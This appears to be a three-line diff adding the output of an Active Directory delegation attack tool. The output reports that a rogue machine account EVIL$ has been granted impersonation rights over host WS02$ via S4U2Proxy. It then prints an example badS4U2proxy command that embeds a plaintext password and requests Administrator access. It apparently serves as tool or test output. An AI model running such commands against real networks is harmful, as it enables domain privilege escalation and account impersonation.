@@ -1,0 +1,3 @@
+[!] No security descriptor has been returned, a new one will be created
+[+] EVIL$ can now impersonate users on WS02$ via S4U2Proxy
+[+] e.g. badS4U2proxy 'kerberos+pw://pfa.local\l.fontaine:Football1@10.10.10.10/?serverip=10.10.10.10' 'HOST/WS02$@pfa.local' 'Administrator@pfa.local'
